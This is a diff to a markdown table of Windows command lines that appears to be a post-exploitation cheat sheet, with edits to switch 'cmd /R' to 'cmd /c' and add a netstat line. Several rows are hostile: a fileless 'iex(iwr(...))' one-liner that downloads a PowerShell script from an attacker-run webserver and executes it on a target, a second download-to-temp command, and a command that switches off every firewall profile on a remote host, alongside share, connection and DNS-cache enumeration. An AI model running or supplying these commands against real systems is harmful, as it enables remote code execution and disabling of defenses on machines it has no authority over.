@@ -42,11 +42,12 @@
 
 |cmdline|Description|
 |---|---|
-|cmd /R netsh advfirewall show allprofiles|List of firewall rules|
+|cmd /c netsh advfirewall show allprofiles|List of firewall rules|
 |Get-SmbShare\|Select-Object Name,Path,Description|List SMB shares|
+|cmd /c netstat -ano\|findstr "ESTABLISHED"|List established connections|
 |python -m http.server --bind 192.168.1.72 8080|start webserver in current directory|
 |NET SESSION && if %ERRORLEVEL% EQU 0 (netsh advfirewall set allprofiles state off)|Stop remote firewall|
-|cmd /R ipconfig /displaydns \| findstr /C:"Record Name" /C:"A (Host) Record"|List Remote-Host DNS Entrys|
+|cmd /c ipconfig /displaydns \| findstr /C:"Record Name" /C:"A (Host) Record"|List Remote-Host DNS Entrys|
 |iex(iwr("http://192.168.1.72/webserver.ps1"))|download cmdlet to target machine and exec (fileless)|
 |iwr -Uri http://192.168.1.72/webserver.ps1 -OutFile $env:tmp\webserver.ps1|download cmdlet to target machine|
 
